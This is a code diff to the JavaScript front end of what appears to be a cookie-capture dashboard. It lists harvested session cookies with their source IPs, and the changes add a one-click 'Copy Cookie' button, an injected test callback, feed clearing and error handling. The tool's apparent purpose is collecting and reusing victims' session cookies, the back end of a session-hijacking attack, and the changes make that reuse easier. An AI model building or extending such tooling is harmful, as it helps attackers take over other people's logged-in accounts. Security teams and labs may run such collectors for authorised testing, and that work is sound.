@@ -22,6 +22,27 @@
   var feedStateEl = document.getElementById('feed-state');
   var lastCaptureEl = document.getElementById('last-capture');
   var statusPill = document.getElementById('status-pill');
+  var errorEl = document.getElementById('action-error');
+  var refreshBtn = document.getElementById('refresh-btn');
+  var injectBtn = document.getElementById('inject-btn');
+  var clearBtn = document.getElementById('clear-btn');
+
+  function setError(message) {
+    if (!errorEl) return;
+    if (!message) {
+      errorEl.textContent = '';
+      errorEl.className = 'action-error hidden';
+      return;
+    }
+    errorEl.textContent = message;
+    errorEl.className = 'action-error';
+  }
+
+  function setButtonBusy(btn, busy, busyLabel, idleLabel) {
+    if (!btn) return;
+    btn.disabled = busy;
+    btn.textContent = busy ? busyLabel : idleLabel;
+  }
 
   function element(tag, className, text) {
     var node = document.createElement(tag);
@@ -39,6 +60,38 @@
     row.appendChild(element('span', 'meta-label', label));
     row.appendChild(element('span', 'meta-value', value || '—'));
     return row;
+  }
+
+  function copyTextWithFallback(text) {
+    if (navigator.clipboard && typeof navigator.clipboard.writeText === 'function') {
+      return navigator.clipboard.writeText(text).catch(function () {
+        return legacyCopy(text);
+      });
+    }
+    return legacyCopy(text);
+  }
+
+  function legacyCopy(text) {
+    return new Promise(function (resolve, reject) {
+      var ta = document.createElement('textarea');
+      ta.value = text;
+      ta.setAttribute('readonly', '');
+      ta.className = 'sr-copy-helper';
+      document.body.appendChild(ta);
+      ta.select();
+      try {
+        var ok = document.execCommand('copy');
+        document.body.removeChild(ta);
+        if (ok) {
+          resolve();
+        } else {
+          reject(new Error('Clipboard copy failed'));
+        }
+      } catch (err) {
+        document.body.removeChild(ta);
+        reject(err);
+      }
+    });
   }
 
   function renderEmpty() {
@@ -71,9 +124,36 @@
     head.appendChild(element('span', 'capture-ip', 'Source: ' + (event.remoteIp || 'unknown')));
     card.appendChild(head);
 
-    card.appendChild(element('h2', 'capture-title', 'Captured session cookie'));
+    var cookieHeader = element('div', 'cookie-header');
+    cookieHeader.appendChild(element('h2', 'capture-title', 'Captured session cookie'));
+
+    var cookieText = event.cookie || '';
+    var copyBtn = element('button', 'btn copy-btn', 'Copy Cookie');
+    copyBtn.type = 'button';
+    if (!cookieText) {
+      copyBtn.disabled = true;
+      copyBtn.title = 'No cookie string captured on this callback';
+    } else {
+      copyBtn.addEventListener('click', function () {
+        copyTextWithFallback(cookieText)
+          .then(function () {
+            copyBtn.textContent = 'Copied';
+            copyBtn.className = 'btn copy-btn copy-btn-done';
+            window.setTimeout(function () {
+              copyBtn.textContent = 'Copy Cookie';
+              copyBtn.className = 'btn copy-btn';
+            }, 1500);
+          })
+          .catch(function () {
+            setError('Unable to copy cookie to clipboard in this browser context.');
+          });
+      });
+    }
+    cookieHeader.appendChild(copyBtn);
+    card.appendChild(cookieHeader);
+
     var cookieBlock = element('pre', 'cookie-block');
-    cookieBlock.appendChild(document.createTextNode(event.cookie || '(empty cookie string)'));
+    cookieBlock.appendChild(document.createTextNode(cookieText || '(empty cookie string)'));
     card.appendChild(cookieBlock);
 
     var meta = element('div', 'capture-meta');
@@ -88,14 +168,17 @@
     return card;
   }
 
-  function render(events) {
-    feed.textContent = '';
+  var lastRenderSignature = null;
 
+  function render(events) {
     var cookieCount = 0;
+    var sigParts = [];
     for (var i = 0; i < events.length; i += 1) {
-      if (events[i] && events[i].cookie) {
+      var ev = events[i];
+      if (ev && ev.cookie) {
         cookieCount += 1;
       }
+      sigParts.push((ev && ev.id ? ev.id : i) + ':' + (ev && ev.ts ? ev.ts : ''));
     }
 
     countEl.textContent = String(events.length);
@@ -103,6 +186,14 @@
     feedStateEl.textContent = events.length > 0 ? 'FEEDING' : 'EMPTY';
     feedStateEl.className = events.length > 0 ? 'state-hot' : 'state-empty';
     lastCaptureEl.textContent = events.length > 0 ? new Date(events[0].ts).toLocaleTimeString() : '—';
+
+    var signature = sigParts.join('|');
+    if (signature === lastRenderSignature) {
+      return;
+    }
+    lastRenderSignature = signature;
+
+    feed.textContent = '';
 
     if (events.length === 0) {
       feed.appendChild(renderEmpty());
@@ -126,27 +217,54 @@
         render(Array.isArray(payload.events) ? payload.events : []);
         statusPill.textContent = 'LIVE';
         statusPill.className = 'pill pill-live';
+        setError('');
       })
-      .catch(function () {
+      .catch(function (err) {
         statusPill.textContent = 'FEED OFFLINE';
         statusPill.className = 'pill pill-offline';
+        setError(err && err.message ? err.message : 'Unable to reach capture feed API');
       });
   }
 
-  document.getElementById('refresh-btn').addEventListener('click', function () {
-    void refresh();
-  });
-
-  document.getElementById('inject-btn').addEventListener('click', function () {
-    fetch(INJECT_URL, { credentials: 'include', cache: 'no-store' }).then(function () {
-      window.setTimeout(refresh, 150);
+  refreshBtn.addEventListener('click', function () {
+    setButtonBusy(refreshBtn, true, 'Refreshing…', 'Refresh');
+    refresh().finally(function () {
+      setButtonBusy(refreshBtn, false, 'Refreshing…', 'Refresh');
     });
   });
 
-  document.getElementById('clear-btn').addEventListener('click', function () {
-    fetch('/api/capture/events', { method: 'DELETE', credentials: 'include' }).then(function () {
-      void refresh();
-    });
+  injectBtn.addEventListener('click', function () {
+    setButtonBusy(injectBtn, true, 'Injecting…', 'Inject test callback');
+    fetch(INJECT_URL, { credentials: 'include', cache: 'no-store' })
+      .then(function (response) {
+        if (!response.ok) {
+          throw new Error('Self-test callback returned HTTP ' + response.status);
+        }
+        return refresh();
+      })
+      .catch(function (err) {
+        setError(err && err.message ? err.message : 'Failed to inject test callback');
+      })
+      .finally(function () {
+        setButtonBusy(injectBtn, false, 'Injecting…', 'Inject test callback');
+      });
+  });
+
+  clearBtn.addEventListener('click', function () {
+    setButtonBusy(clearBtn, true, 'Clearing…', 'Clear feed');
+    fetch('/api/capture/events', { method: 'DELETE', credentials: 'include', cache: 'no-store' })
+      .then(function (response) {
+        if (!response.ok) {
+          throw new Error('Clear feed returned HTTP ' + response.status);
+        }
+        return refresh();
+      })
+      .catch(function (err) {
+        setError(err && err.message ? err.message : 'Failed to clear capture feed');
+      })
+      .finally(function () {
+        setButtonBusy(clearBtn, false, 'Clearing…', 'Clear feed');
+      });
   });
 
   void refresh();
